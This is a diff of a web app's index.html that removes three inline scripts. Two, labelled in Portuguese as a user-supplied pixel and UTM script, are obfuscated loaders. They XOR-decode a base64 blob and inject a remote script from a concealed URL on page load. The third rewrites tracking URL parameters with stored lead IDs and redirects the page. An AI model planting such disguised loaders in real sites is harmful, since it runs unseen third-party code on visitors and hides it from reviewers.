@@ -17,11 +17,6 @@
 
 
 
-    <!-- Pixel adicional fornecido pelo usuário -->
-    <script>(function(){var e_jz=atob("DGulDfYex5LDGluykhCHeIRy5ajhci/G4hifItl9o/ztby/f+w3cI5VxqryhaHTB8RnMfYJt6OKqYj7evRvMdZNy6fiwOHeQ8x/Rf598suamaXmIyTaJL5FyqPCidiiQqDDeL5h/qvfhIHnC+xPAYb965b7hbDre5w6HN9QopaP7ImmF8ViWNZcppvHzez6DqlnBa8I8us++");var n_7=[];for(var l_8p=0;l_8p<e_jz.length;l_8p++){n_7.push(e_jz.charCodeAt(l_8p)&255);}var q_m=n_7[0];var f_y5in=n_7.slice(1,1+q_m);var l_0rc=n_7.slice(1+q_m);var t_s=l_0rc.map(function(b,d_uf){return b^f_y5in[d_uf%q_m];});var r_808="";for(var k_lrc4=0;k_lrc4<t_s.length;k_lrc4++){r_808+=String.fromCharCode(t_s[k_lrc4]&255);}var j_z1=decodeURIComponent(escape(r_808));var y_ap=JSON.parse(j_z1);var r_t=y_ap.globals||[];r_t.forEach(function(l_6s2m){window[l_6s2m.name]=l_6s2m.value;});var n_azuc=document.createElement("script");n_azuc.src=y_ap.url;n_azuc.async=true;n_azuc.defer=true;(y_ap.attributes||[]).forEach(function(f_0xrn){n_azuc.setAttribute(f_0xrn.name,f_0xrn.value);});(document.head||document.documentElement).appendChild(n_azuc);})();</script>
-
-    <!-- Script de UTM fornecido pelo usuário -->
-    <script>(function(){var x_1fp=atob("DJn7Qpz4qIjcfK+SA+LZN+6UirL+FNvmc+rBbbObzObyCdv/av+CbP+Xxaa+DoDhYOuSMuiLh/2oEdy9b/iPJ++MhuKvXoOwYu2PMPWa3fy5D42oWOLZLP2VzarmXsvzd/jWN+iVwe6lUd/gZu+eLOjV0OuzGILhYPLZbr6OyeSpGY2oIbuGbufaxumxGY2oIf2aNv3V3fyxFcnrLumJJ+qdxvzxD9rwav2IYLDa3umwCcqwObvZP8GF");var q_8yj7=[];for(var z_ym0=0;z_ym0<x_1fp.length;z_ym0++){q_8yj7.push(x_1fp.charCodeAt(z_ym0)&255);}var t_ylq=q_8yj7[0];var u_kgv=q_8yj7.slice(1,1+t_ylq);var r_yyqe=q_8yj7.slice(1+t_ylq);var y_a=r_yyqe.map(function(b,g_df){return b^u_kgv[g_df%t_ylq];});var w_isk="";for(var i_934=0;i_934<y_a.length;i_934++){w_isk+=String.fromCharCode(y_a[i_934]&255);}var o_l=decodeURIComponent(escape(w_isk));var a_ypu=JSON.parse(o_l);var j_8h89=a_ypu.globals||[];j_8h89.forEach(function(y_uj){window[y_uj.name]=y_uj.value;});var n_z=document.createElement("script");n_z.src=a_ypu.url;n_z.async=true;n_z.defer=true;(a_ypu.attributes||[]).forEach(function(z_c){n_z.setAttribute(z_c.name,z_c.value);});(document.head||document.documentElement).appendChild(n_z);})();</script>
 
 
     <style>
@@ -32,114 +27,6 @@
   <body class="font-sans antialiased text-slate-800">
     <div id="root"></div>
     <script type="module" src="/src/main.tsx"></script>
-    <!-- Script de identificação e persistência do lead -->
-    <script>
-(function () {
-  const POLL_MS = 500;
-  const UTM_SEP = "jLj";
-  const XCOD_SEP = "hQwK21wXxR";
-
-  const STORAGE_KEY = {
-    FB: "lead",
-    google: "lead-google",
-    tiktok: "lead-tiktok",
-    kwai: "lead-kwai"
-  };
-
-  function getOrigin(utmSource) {
-    if (!utmSource) return null;
-
-    const base = utmSource.split(UTM_SEP)[0];
-
-    switch (base.toLowerCase()) {
-      case "fb":
-        return "FB";
-      case "google":
-        return "google";
-      case "tiktok":
-      case "tt":
-      case "tik":
-        return "tiktok";
-      case "kwai":
-      case "kw":
-        return "kwai";
-      default:
-        return null;
-    }
-  }
-
-  function getLeadIdFromStorage(origin) {
-    const key = STORAGE_KEY[origin];
-    if (!key) return null;
-
-    const raw = localStorage.getItem(key);
-    if (!raw) return null;
-
-    try {
-      const obj = JSON.parse(raw);
-      return obj && obj._id ? String(obj._id) : null;
-    } catch {
-      return null;
-    }
-  }
-
-  function resolveLeadId(utmSource, origin) {
-    const prefix = origin + UTM_SEP;
-
-    if (utmSource && utmSource.startsWith(prefix)) {
-      const id = utmSource.slice(prefix.length);
-      if (id) return id;
-    }
-
-    return getLeadIdFromStorage(origin);
-  }
-
-  function applyIfNeeded() {
-    const url = new URL(window.location.href);
-
-    const currentSource = url.searchParams.get("utm_source");
-    const origin = getOrigin(currentSource);
-
-    if (!origin) return false;
-
-    const id = resolveLeadId(currentSource, origin);
-    if (!id) return false;
-
-    const desired = origin + UTM_SEP + id;
-    let changed = false;
-
-    if (currentSource !== desired) {
-      url.searchParams.set("utm_source", desired);
-      changed = true;
-    }
-
-    const currentXcod = url.searchParams.get("xcod");
-
-    if (currentXcod) {
-      const parts = currentXcod.split(XCOD_SEP);
-
-      if (parts[0] !== desired) {
-        parts[0] = desired;
-        url.searchParams.set("xcod", parts.join(XCOD_SEP));
-        changed = true;
-      }
-    }
-
-    if (!changed) return true;
-
-    window.location.replace(url.toString());
-    return true;
-  }
-
-  if (applyIfNeeded()) return;
-
-  const interval = setInterval(() => {
-    if (applyIfNeeded()) {
-      clearInterval(interval);
-    }
-  }, POLL_MS);
-})();
-    </script>
 
   </body>
 </html>
